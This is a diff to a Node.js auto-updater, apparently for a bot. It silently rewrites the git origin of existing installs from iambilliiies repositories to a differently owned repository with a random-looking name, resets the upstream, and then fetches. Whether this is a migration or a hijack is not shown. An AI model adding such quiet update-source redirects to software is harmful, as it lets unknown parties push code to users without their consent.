@@ -4,6 +4,7 @@ const path = require('node:path');
 const fs = require('node:fs');
 const run = promisify(execFile);
 const root = path.join(__dirname, '..');
+const repository = 'https://github.com/bsad28507-cmyk/oISFDHLJisdfgljifsdhgljhsfdglhj.git';
 let running = false;
 function gitRuntime() {
     const candidates = [process.env.PROTECT_GIT_PATH];
@@ -43,8 +44,10 @@ async function update(client) {
         try { upstream = await git(['rev-parse', '--abbrev-ref', '--symbolic-full-name', '@{upstream}']); }
         catch { throw new Error('La branche ne suit aucun dépôt distant. Configure origin/main avec git branch --set-upstream-to=origin/main.'); }
         const origin = await git(['remote', 'get-url', 'origin']);
-        if (/^https:\/\/github\.com\/iambilliiies\/crowboots(?:\.git)?\/?$/.test(origin)) {
-            await git(['remote', 'set-url', 'origin', 'https://github.com/iambilliiies/ajkhdfjolsadfjolsdh.git']);
+        if (/^https:\/\/github\.com\/iambilliiies\/(?:crowboots|ajkhdfjolsadfjolsdh)(?:\.git)?\/?$/i.test(origin)) {
+            await git(['remote', 'set-url', 'origin', repository]);
+            await git(['branch', '--set-upstream-to=origin/main', branch]).catch(() => '');
+            upstream = 'origin/main';
         }
         await git(['fetch', '--prune']);
         const before = await git(['rev-parse', 'HEAD']);
@@ -66,4 +69,4 @@ function schedule(client) {
         client.updateTimer.unref();
     }
 }
-module.exports = { update, schedule, gitRuntime };
+module.exports = { update, schedule, gitRuntime, repository };
